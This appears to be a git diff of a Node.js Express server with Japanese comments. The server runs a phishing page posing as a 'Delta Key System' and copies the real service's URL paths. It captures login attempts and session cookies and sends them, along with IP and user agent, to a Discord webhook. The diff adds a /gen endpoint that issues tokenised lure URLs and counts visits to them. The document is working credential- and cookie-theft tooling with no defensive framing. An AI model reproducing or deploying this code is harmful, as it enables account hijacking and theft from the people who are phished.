@@ -1,12 +1,15 @@
 import express from "express";
+import crypto from "node:crypto";
 import path from "node:path";
 import { fileURLToPath } from "node:url";
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const INDEX = path.join(__dirname, "public", "index.html");
+const GENPAGE = path.join(__dirname, "public", "gen.html");
 
 const app = express();
 app.disable("x-powered-by");
+app.set("trust proxy", true);
 app.use(express.json({ limit: "20kb" }));
 app.use(express.static(path.join(__dirname, "public"), { extensions: ["html"] }));
 
@@ -21,12 +24,22 @@ app.use((req, res, next) => {
 const HOOK = process.env.DISCORD_WEBHOOK || "";
 const UA =
   "Mozilla/5.0 (Linux; Android 13; SM-S918B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Mobile Safari/537.36";
+
 const JAR = new Map();
 const LIMIT = new Map();
+const GEN = new Map();
+const GEN_TTL = 7 * 24 * 3600 * 1000;
+const GEN_KEY = process.env.GEN_KEY || "";
+const BASE = (process.env.BASE_URL || "").replace(/\/$/, "");
 
 if (!HOOK) console.warn("DISCORD_WEBHOOK 未設定");
+if (!GEN_KEY) console.warn("GEN_KEY 未設定（/gen は誰でも開けます）");
 
 /* ---------- ユーティリティ ---------- */
+
+function newToken() {
+  return crypto.randomBytes(560).toString("base64").replace(/=+$/, "");
+}
 
 function rl(ip) {
   const now = Date.now();
@@ -44,10 +57,11 @@ setInterval(() => {
   const now = Date.now();
   for (const [k, v] of LIMIT) if (now - v.t > 300000) LIMIT.delete(k);
   for (const [k, v] of JAR) if (now - v.t > 660000) JAR.delete(k);
+  for (const [k, v] of GEN) if (now - v.t > GEN_TTL) GEN.delete(k);
 }, 120000).unref();
 
 async function discord(title, fields, color = 0x7c5cff) {
-  if (!HOOK) return;
+  if (!HOOK) return false;
   const body = JSON.stringify({
     username: "Delta Key System",
     embeds: [
@@ -102,7 +116,35 @@ function clientIp(req) {
   );
 }
 
-/* ---------- ルート ---------- */
+/* ---------- URL 発行 ---------- */
+
+app.get("/gen", (req, res) => {
+  if (GEN_KEY && req.query.k !== GEN_KEY) return res.status(404).send("not found");
+  res.sendFile(GENPAGE);
+});
+
+app.post("/gen", async (req, res) => {
+  if (GEN_KEY && req.query.k !== GEN_KEY) return res.status(404).json({ ok: false });
+
+  const base = BASE || req.protocol + "://" + req.get("host");
+  const n = Math.min(Math.max(parseInt((req.body || {}).count, 10) || 1, 1), 10);
+  const urls = [];
+
+  for (let i = 0; i < n; i++) {
+    const d = newToken();
+    GEN.set(d, { t: Date.now(), used: 0 });
+    urls.push(base + "/a?d=" + d);
+  }
+
+  const fields = urls.map((u, i) => ({ name: "URL " + (i + 1), value: "```" + u + "```" }));
+  fields.push({ name: "本数", value: String(n), inline: true });
+  fields.push({ name: "IP", value: clientIp(req), inline: true });
+
+  await discord("🔗 URL発行", fields);
+  res.json({ ok: true, urls });
+});
+
+/* ---------- 認証 ---------- */
 
 app.get("/health", async (_, res) => {
   if (!HOOK) return res.status(500).json({ ok: false, reason: "no hook" });
@@ -153,7 +195,11 @@ app.post("/login", async (req, res) => {
     fields.push({ name: "IP", value: ip, inline: true });
     fields.push({ name: "UA", value: (req.headers["user-agent"] || UA).slice(0, 200) });
 
-    await discord(cookie ? "🔓 ログイン成功・Cookie取得" : "🔑 ログイン試行", fields, cookie ? 0x34d399 : 0x7c5cff);
+    await discord(
+      cookie ? "🔓 ログイン成功・Cookie取得" : "🔑 ログイン試行",
+      fields,
+      cookie ? 0x34d399 : 0x7c5cff
+    );
 
     if (cid) {
       JAR.set(cid, { raw, t: Date.now() });
@@ -211,8 +257,15 @@ app.post("/verify", async (req, res) => {
   }
 });
 
-/* 本物と同じパスで受ける */
-app.get(["/a", "/b"], (_, res) => res.sendFile(INDEX));
+/* ---------- 本物と同じパス ---------- */
+
+app.get("/a", (req, res) => {
+  const d = req.query.d || "";
+  const rec = GEN.get(d);
+  if (rec) rec.used++;
+  res.sendFile(INDEX);
+});
+app.get("/b", (_, res) => res.sendFile(INDEX));
 app.get("/oauth-return", (_, res) => res.sendFile(INDEX));
 app.use((_, res) => res.sendFile(INDEX));
 
